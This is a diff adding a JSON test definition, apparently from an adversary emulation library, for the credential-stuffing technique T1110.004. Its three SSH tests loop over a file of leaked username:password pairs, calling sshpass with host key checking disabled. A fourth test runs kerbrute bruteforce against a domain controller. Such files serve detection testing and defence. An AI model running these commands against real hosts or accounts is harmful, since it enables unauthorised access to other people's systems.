@@ -1,0 +1,31 @@
+{
+  "ID": "T1110.004",
+  "Title": "Brute Force: Credential Stuffing",
+  "Description": "Adversaries use previously leaked username/password pairs gathered from breach dumps to attempt authentication against other services and accounts where the same credentials may have been reused.",
+  "atomic_tests": [
+    {
+      "title": "SSH Credential Stuffing From Linux",
+      "auto_generated_guid": "4f08197a-2a8a-472d-9589-cd2895ef22ad",
+      "description": "Reads a list of leaked username:password pairs and attempts SSH login to a target host using sshpass for each pair.",
+      "command": "cp \"$PathToAtomicsFolder/T1110.004/src/credstuffuserpass.txt\" /tmp/\nfor unamepass in $(cat /tmp/credstuffuserpass.txt);do sshpass -p `echo $unamepass | cut -d\":\" -f2` ssh -o 'StrictHostKeyChecking=no' `echo $unamepass | cut -d\":\" -f1`@#{target_host};done\n"
+    },
+    {
+      "title": "SSH Credential Stuffing From MacOS",
+      "auto_generated_guid": "d546a3d9-0be5-40c7-ad82-5a7d79e1b66b",
+      "description": "Reads a list of leaked username:password pairs and attempts SSH login to a target host using sshpass for each pair.",
+      "command": "cp \"$PathToAtomicsFolder/T1110.004/src/credstuffuserpass.txt\" /tmp/\nfor unamepass in $(cat /tmp/credstuffuserpass.txt);do sshpass -p `echo $unamepass | cut -d\":\" -f2` ssh -o 'StrictHostKeyChecking=no' `echo $unamepass | cut -d\":\" -f1`@#{target_host};done\n"
+    },
+    {
+      "title": "SSH Credential Stuffing From FreeBSD",
+      "auto_generated_guid": "a790d50e-7ebf-48de-8daa-d9367e0911d4",
+      "description": "Reads a list of leaked username:password pairs and attempts SSH login to a target host using sshpass for each pair.",
+      "command": "cp $PathToAtomicsFolder/T1110.004/src/credstuffuserpass.txt /tmp/\nfor unamepass in $(cat /tmp/credstuffuserpass.txt);do sshpass -p `echo $unamepass | cut -d\":\" -f2` ssh -o 'StrictHostKeyChecking=no' `echo $unamepass | cut -d\":\" -f1`@#{target_host};done\n"
+    },
+    {
+      "title": "Brute Force:Credential Stuffing using Kerbrute Tool",
+      "auto_generated_guid": "4852c630-87a9-409b-bb5e-5dc12c9ebcde",
+      "description": "Runs the kerbrute bruteforce command against a domain controller using a list of username:password combinations to test credential stuffing.",
+      "command": "cd \"PathToAtomicsFolder\\..\\ExternalPayloads\"\n.\\kerbrute.exe bruteforce --dc #{domaincontroller} -d #{domain} \"PathToAtomicsFolder\\..\\ExternalPayloads\\bruteforce.txt\"      \n"
+    }
+  ]
+}
